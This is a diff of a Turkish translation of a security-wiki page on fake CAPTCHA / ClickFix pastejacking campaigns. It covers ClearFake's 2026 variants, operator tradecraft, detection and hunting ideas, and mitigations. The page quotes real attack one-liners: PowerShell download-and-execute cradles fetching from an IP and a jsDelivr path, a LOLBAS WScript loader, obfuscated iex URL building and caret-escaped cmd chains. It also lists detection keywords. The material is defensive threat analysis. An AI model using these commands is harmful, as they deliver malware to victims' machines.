-- macOS endpoint: Tarayıcı olayları yakınında Terminal/iTerm'in `bash`/`curl`/`base64 -d` çalıştırması ve `nohup` kullanması; terminal kapandıktan sonra da çalışan arka plan işleri.
-- `RunMRU` Win+R geçmişini ve pano yazma işlemlerini, ardından oluşturulan konsol süreçleriyle ilişkilendirin.
+IUAM tarzı yemlere özgü tespit ve avlama fikirleri
+- Web: Pano API’sini doğrulama bileşenlerine bağlayan sayfalar; görüntülenen metin ile pano içeriğinin uyuşmaması; şüpheli bağlamlarda `navigator.userAgent` dallanması; Tailwind + tek sayfalı değiştirme.
+- Windows uç noktası: Tarayıcı etkileşiminden kısa süre sonra `explorer.exe` → `powershell.exe`/`cmd.exe`; `%TEMP%` konumundan çalıştırılan batch/MSI yükleyicileri.
+- macOS uç noktası: Tarayıcı olayları yakınında Terminal/iTerm’in `bash`/`curl`/`base64 -d` süreçlerini `nohup` ile başlatması; terminal kapandıktan sonra da çalışan arka plan işleri.
+- `RunMRU` Win+R geçmişini ve pano yazma olaylarını, ardından oluşturulan konsol süreçleriyle ilişkilendirin.
 
 Destekleyici teknikler için ayrıca bkz.
 
@@ -245,52 +245,52 @@ clone-a-website.md
 homograph-attacks.md
 {{#endref}}
 
-## 2026'da sahte CAPTCHA / ClickFix gelişmeleri (ClearFake, Scarlet Goldfinch)
+## <span class="translation-source-anchor" id="2026-fake-captcha--clickfix-evolutions-clearfake-scarlet-goldfinch"></span>2026 sahte CAPTCHA / ClickFix evrimi (ClearFake, Scarlet Goldfinch)
 
-- ClearFake, WordPress sitelerini ele geçirmeye ve güncel tuzak mantığını çekmek için harici sunucuları (Cloudflare Workers, GitHub/jsDelivr) ve hatta blockchain “etherhiding” çağrılarını (ör. `bsc-testnet.drpc[.]org` gibi Binance Smart Chain API uç noktalarına POST istekleri) zincirleyen loader JavaScript kodu enjekte etmeye devam ediyor. Son dönem kaplamalarda, kullanıcıları bir şey indirmek yerine tek satırlık komut kopyalayıp yapıştırmaya yönlendiren sahte CAPTCHA'lar (T1204.004) yoğun olarak kullanılıyor.<sup>[[6]](#references)</sup>
-- İlk çalıştırma giderek daha fazla imzalı script host'larına/LOLBAS'a devrediliyor. Ocak 2026 zincirlerinde, daha önce kullanılan `mshta` yerine yerleşik `SyncAppvPublishingServer.vbs` kullanıldı; bu betik `WScript.exe` üzerinden çalıştırılıyor ve uzak içeriği getirmek için PowerShell benzeri argümanlar, takma adlar ve joker karakterler kullanıyor:<sup>[[6]](#references)</sup>
+- ClearFake, WordPress sitelerini ele geçirmeyi ve harici sunucuları (Cloudflare Workers, GitHub/jsDelivr) zincirleyen yükleyici JavaScript’ini, hatta güncel yem mantığını çekmek için blok zincirindeki “etherhiding” çağrılarını (ör. Binance Smart Chain API uç noktalarına yapılan `bsc-testnet.drpc[.]org` gibi POST istekleri) kullanarak sürdürmektedir. Son dönemdeki yer paylaşımları, herhangi bir şey indirmek yerine kullanıcılara tek satırlık bir komutu kopyalayıp yapıştırmalarını söyleyen sahte CAPTCHA’ları (T1204.004) yoğun biçimde kullanıyor.<sup>[[6]](#references)</sup>
+- İlk çalıştırma giderek imzalı betik sunucularına/LOLBAS’a devrediliyor. Ocak 2026 zincirlerinde önceki `mshta` kullanımı yerine, yerleşik `SyncAppvPublishingServer.vbs` kullanıldı ve uzak içeriği almak için PowerShell benzeri, diğer adlar/ joker karakterler içeren bağımsız değişkenlerle `WScript.exe` üzerinden çalıştırıldı:<sup>[[6]](#references)</sup>
 
 ```cmd
 "C:\WINDOWS\System32\WScript.exe" "C:\WINDOWS\system32\SyncAppvPublishingServer.vbs" "n;&(gal i*x)(&(gcm *stM*) 'cdn.jsdelivr[.]net/gh/grading-chatter-dock73/vigilant-bucket-gui/p1lot')"
 ```
 
-  - `SyncAppvPublishingServer.vbs` imzalıdır ve normalde App-V tarafından kullanılır; `WScript.exe` ve sıra dışı argümanlarla (`gal`/`gcm` alias’ları, wildcard içeren cmdlet’ler, jsDelivr URL’leri) birlikte kullanıldığında ClearFake için yüksek sinyalli bir LOLBAS aşamasına dönüşür.<sup>[[6]](#references)</sup>
-- Şubat 2026’daki sahte CAPTCHA payload’ları yeniden saf PowerShell indirme zincirlerine yöneldi. İki canlı örnek:<sup>[[6]](#references)</sup>
+  - `SyncAppvPublishingServer.vbs` imzalıdır ve normalde App-V tarafından kullanılır; `WScript.exe` ve alışılmadık bağımsız değişkenlerle (`gal`/`gcm` diğer adları, joker karakterli cmdlet’ler, jsDelivr URL’leri) birlikte kullanıldığında ClearFake için yüksek sinyalli bir LOLBAS aşamasına dönüşür.<sup>[[6]](#references)</sup>
+- Şubat 2026’daki sahte CAPTCHA yükleri, tamamen PowerShell indirme düzeneklerine geri döndü. Etkin iki örnek:<sup>[[6]](#references)</sup>
 
 ```powershell
 "C:\Windows\system32\WindowsPowerShell\v1.0\PowerShell.exe" -c iex(irm 158.94.209[.]33 -UseBasicParsing)
 "C:\Windows\system32\WindowsPowerShell\v1.0\PowerShell.exe" -w h -c "$w=New-Object -ComObject WinHttp.WinHttpRequest.5.1;$w.Open('GET','https[:]//cdn[.]jsdelivr[.]net/gh/www1day7/msdn/fase32',0);$w.Send();$f=$env:TEMP+'\FVL.ps1';$w.ResponseText>$f;powershell -w h -ep bypass -f $f"
 ```
 
-  - İlk zincir, bellek içi bir `iex(irm ...)` grabber'dır; ikincisi `WinHttp.WinHttpRequest.5.1` aracılığıyla aşamalandırma yapar, geçici bir `.ps1` yazar ve ardından gizli bir pencerede `-ep bypass` ile başlatır.<sup>[[6]](#references)</sup>
+  - İlk zincir, bellekte çalışan bir `iex(irm ...)` indiricisidir; ikincisi ise `WinHttp.WinHttpRequest.5.1` üzerinden aşamalandırma yapar, geçici bir `.ps1` dosyası yazar ve ardından gizli bir pencerede `-ep bypass` ile başlatır.<sup>[[6]](#references)</sup>
 
-Bu varyantlar için tespit/avlama ipuçları
-- Süreç hiyerarşisi: tarayıcı → `explorer.exe` → pano yazma/Win+R işlemlerinin hemen ardından `wscript.exe ...SyncAppvPublishingServer.vbs` veya PowerShell cradles.
-- Komut satırı anahtar sözcükleri: `SyncAppvPublishingServer.vbs`, `WinHttp.WinHttpRequest.5.1`, `-UseBasicParsing`, `%TEMP%\FVL.ps1`, jsDelivr/GitHub/Cloudflare Worker etki alanları veya ham IP kullanan `iex(irm ...)` kalıpları.
-- Ağ: web gezintisinden kısa süre sonra script host'larından/PowerShell'den CDN worker host'larına veya blockchain RPC uç noktalarına giden trafik.
-- Dosya/kayıt defteri: `%TEMP%` altında geçici `.ps1` oluşturulması ve bu tek satırlı komutları içeren RunMRU girdileri; harici URL'lerle veya gizlenmiş takma ad dizeleriyle çalışan imzalı script LOLBAS'ları (WScript/cscript/mshta) engelleyin/uyarı oluşturun.
+Bu varyantlara yönelik tespit/avlama ipuçları
+- Süreç zinciri: tarayıcı → `explorer.exe` → pano yazma/Win+R olaylarının hemen ardından `wscript.exe ...SyncAppvPublishingServer.vbs` veya PowerShell indirme düzenekleri.
+- Komut satırı anahtar sözcükleri: `SyncAppvPublishingServer.vbs`, `WinHttp.WinHttpRequest.5.1`, `-UseBasicParsing`, `%TEMP%\FVL.ps1`, jsDelivr/GitHub/Cloudflare Worker etki alanları veya ham IP’li `iex(irm ...)` kalıpları.
+- Ağ: Web’de gezinmenin hemen ardından betik sunucularından/PowerShell’den CDN worker sunucularına veya blok zinciri RPC uç noktalarına giden bağlantılar.
+- Dosya/kayıt defteri: `%TEMP%` altında geçici `.ps1` oluşturulması ve bu tek satırlık komutları içeren RunMRU girdileri; harici URL’lerle veya gizlenmiş diğer ad dizeleriyle çalışan imzalı betik LOLBAS’ları (WScript/cscript/mshta) engelleyin/uyarı oluşturun.
 
-## Haziran 2026 ClickFix tradecraft: yapıştırma telemetrisi, sahte doğrulama yorumları ve LOLBin zincirleme
+## <span class="translation-source-anchor" id="june-2026-clickfix-tradecraft-paste-telemetry-fake-verification-comments-and-lolbin-chaining"></span>Haziran 2026 ClickFix taktikleri: yapıştırma telemetrisi, sahte doğrulama yorumları ve LOLBin zincirleme
 
-Red Canary'nin yakın tarihli telemetrisi, istikrarlı göstergenin **tek bir kesin komut olmadığını**; bunun yerine **kullanıcı yardımıyla yapıştırıp çalıştırma**, **güvenilir yorumlayıcılar/LOLBin'ler**, **gizlenmiş bayraklar**, **uzaktan alma** ve **anında çalıştırma** bileşiminin belirleyici olduğunu gösteriyor.<sup>[[7]](#references)</sup>
+Red Canary’nin yakın dönem telemetrisi, istikrarlı göstergenin **tek bir kesin komut** değil; **kullanıcı yardımıyla yapıştırıp çalıştırma**, **güvenilir yorumlayıcılar/LOLBIN’ler**, **gizlenmiş bayraklar**, **uzaktan alma** ve **hemen çalıştırma** birleşimi olduğunu gösteriyor.<sup>[[7]](#references)</sup>
 
-### Dikkat çeken operatör kalıpları
+### <span class="translation-source-anchor" id="notable-operator-patterns"></span>Dikkat çeken operatör kalıpları
 
-- **Yapıştırma onayı telemetrisi**: bazı payload'lar gerçek aşamadan önce `curl -fsS -4 --connect-timeout 5 --max-time 10 -X POST ... /api/metrics/run?event=pasted` komutunu çağırır. Bu, pencereyi kısa ve sessiz tutarken kullanıcı etkileşimini doğrular.
-- **Sahte doğrulama yorumları**: PowerShell tek satırlı komutlarının sonuna `# Security check ✔️ I'm not a robot Verification ID: 138105` gibi dizeler eklenebilir; böylece komut Run / `cmd.exe` / PowerShell geçmişine yapıştırıldıktan sonra CAPTCHA ile ilgiliymiş gibi görünmeye devam eder.
-- **Dinamik URL oluşturma**: `iex(irm(('ccud'+'mcx')+('.x'+'yz/u')))` komut satırında sabit bir URL bulunmasını önlerken bellek içi indirme ve çalıştırma işlemini yine de gerçekleştirir.
-- **Kamufle edilmiş yükleyici çalıştırma**: `"C:\WINDOWS\system32\msIeXec.exe" -PAcKᵃGE http://... /Q`, kırılgan tespit mekanizmalarını atlatmak için bayraklarda alışılmadık büyük/küçük harf kullanımı ve Unicode benzeri karakterlerden yararlanırken yine de `msiexec.exe`'ye benzer.
-- **Şapka karakteriyle kaçış uygulanmış LOLBin zincirleri**: `cmd.exe`, anahtar sözcükleri `^` kaçışlarıyla gizleyebilir (`s^t^a^r^t`, `^c^u^r^l^`, `^m^s^h^t^a^`), iç içe kabuğu küçültülmüş olarak başlatabilir, saldırgan içeriği `.pdf` gibi zararsız bir uzantıyla kaydedebilir ve ardından `mshta` üzerinden çalıştırabilir.<sup>[[7]](#references)</sup>
-## Azaltma
+- **Yapıştırma onayı telemetrisi**: bazı yükler, asıl aşamadan önce `curl -fsS -4 --connect-timeout 5 --max-time 10 -X POST ... /api/metrics/run?event=pasted` çağrısı yapar. Bu, pencereyi kısa ve sessiz tutarken kullanıcı etkileşimini doğrular.
+- **Sahte doğrulama yorumları**: PowerShell tek satırlık komutları, yapıştırıldıktan sonra komut hâlâ CAPTCHA ile ilgiliymiş gibi görünmeye devam etsin diye `# Security check ✔️ I'm not a robot Verification ID: 138105` gibi dizeler ekleyebilir; komut Geçmiş'i, `cmd.exe` veya PowerShell geçmişinde görünür.
+- **Dinamik URL yeniden oluşturma**: `iex(irm(('ccud'+'mcx')+('.x'+'yz/u')))`, bellek içinden indirme ve çalıştırma işlemini yine de gerçekleştirirken komut satırında sabit bir URL görünmesini önler.
+- **Kimliğini gizleyen yükleyiciyi çalıştırma**: `"C:\WINDOWS\system32\msIeXec.exe" -PAcKᵃGE http://... /Q`, kırılgan algılamaları atlatmak için bayraklarda alışılmadık büyük-küçük harf kullanımını ve Unicode benzeri karakterleri kötüye kullanırken yine de `msiexec.exe` gibi görünür.
+- **Şapka karakteriyle kaçışlanmış LOLBin zincirleri**: `cmd.exe`, anahtar sözcükleri `^` kaçışlarıyla gizleyebilir (`s^t^a^r^t`, `^c^u^r^l^`, `^m^s^h^t^a^`), iç içe kabuğu simge durumuna küçültülmüş olarak başlatabilir ve saldırgan içeriğini `.pdf` gibi zararsız görünen bir uzantıyla kaydedebilir, ardından `mshta` aracılığıyla çalıştırabilir.<sup>[[7]](#references)</sup>
+## <span class="translation-source-anchor" id="mitigations"></span>Azaltıcı önlemler
 
-1. Tarayıcıyı güçlendirme – pano yazma erişimini devre dışı bırakın (`dom.events.asyncClipboard.clipboardItem` vb.) veya kullanıcı hareketi gerektirin.
-2. Güvenlik farkındalığı – kullanıcılara hassas komutları *yazmalarını* veya önce bir metin düzenleyiciye yapıştırmalarını öğretin.
-3. PowerShell Constrained Language Mode / Execution Policy ve Application Control kullanarak rastgele tek satırlı komutları engelleyin.
-4. Ağ denetimleri – bilinen pastejacking ve malware C2 etki alanlarına giden istekleri engelleyin.
+1. Tarayıcıyı güçlendirme – pano yazma erişimini devre dışı bırakın (`dom.events.asyncClipboard.clipboardItem` vb.) veya kullanıcı etkileşimini zorunlu kılın.
+2. Güvenlik farkındalığı – kullanıcılara hassas komutları *yazmayı* veya önce bir metin düzenleyiciye yapıştırmayı öğretin.
+3. PowerShell Kısıtlı Dil Modu / Yürütme İlkesi + keyfi tek satırlık komutları engellemek için Uygulama Denetimi.
+4. Ağ denetimleri – bilinen pastejacking ve kötü amaçlı yazılım C2 etki alanlarına giden istekleri engelleyin.
 
-## İlgili Teknikler
+## <span class="translation-source-anchor" id="related-tricks"></span>İlgili Hileler
 
-* **Discord Invite Hijacking**, kullanıcıları kötü amaçlı bir sunucuya çekerek genellikle aynı ClickFix yaklaşımını kötüye kullanır:
+* **Discord Davet Bağlantısı Ele Geçirme** , kullanıcıları kötü amaçlı bir sunucuya çekmek için aynı ClickFix yaklaşımını sıkça kötüye kullanır:
   
 {{#ref}}
   discord-invite-hijacking.md
@@ -298,13 +298,13 @@ Red Canary'nin yakın tarihli telemetrisi, istikrarlı göstergenin **tek bir ke
 
 ## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
-- [1] [ClickFix saldırı vektörünü önleme](https://unit42.paloaltonetworks.com/preventing-clickfix-attack-vector/)
+- [1] [Tıklamayı düzeltin: ClickFix saldırı vektörünü önleme](https://unit42.paloaltonetworks.com/preventing-clickfix-attack-vector/)
 - [2] [Pastejacking PoC – GitHub](https://github.com/dxa4481/Pastejacking)
-- [3] [Check Point Research – Saf Perdenin Ardında: RAT'ten Builder'a, Oradan Coder'a](https://research.checkpoint.com/2025/under-the-pure-curtain-from-rat-to-builder-to-coder/)
-- [4] [ClickFix Fabrikası: IUAM ClickFix Generator'ün İlk Kez Ortaya Çıkarılması](https://unit42.paloaltonetworks.com/clickfix-generator-first-of-its-kind/)
-- [5] [2025, Infostealer yılı](https://www.pentestpartners.com/security-blog/2025-the-year-of-the-infostealer/)
+- [3] [Check Point Research – Saf Perdenin Ardında: RAT'tan Geliştiriciye, Geliştiriciden Kodlayıcıya](https://research.checkpoint.com/2025/under-the-pure-curtain-from-rat-to-builder-to-coder/)
+- [4] [ClickFix Fabrikası: IUAM ClickFix Oluşturucusunun İlk Kez Ortaya Çıkarılması](https://unit42.paloaltonetworks.com/clickfix-generator-first-of-its-kind/)
+- [5] [2025, Bilgi Hırsızlarının Yılı](https://www.pentestpartners.com/security-blog/2025-the-year-of-the-infostealer/)
 - [6] [Red Canary – İstihbarat İçgörüleri: Şubat 2026](https://redcanary.com/blog/threat-intelligence/intelligence-insights-february-2026/)
 - [7] [Red Canary – İstihbarat İçgörüleri: Haziran 2026](https://redcanary.com/blog/threat-intelligence/intelligence-insights-june-2026/)
-- [8] [Check Point Research – Yıldızlardan Olumlu Oylarına: Sahte İtibarın Bir Kripto Pano Korsanına Güç Vermesi](https://research.checkpoint.com/2026/from-stars-to-upvotes-fake-reputation-fueling-a-crypto-clipboard-hijacker/)
+- [8] [Check Point Research – Yıldızlardan Olumlu Oylarına: Kripto Para Pano Ele Geçiricisini Besleyen Sahte İtibar](https://research.checkpoint.com/2026/from-stars-to-upvotes-fake-reputation-fueling-a-crypto-clipboard-hijacker/)
 
 {{#include ../../banners/hacktricks-training.md}}
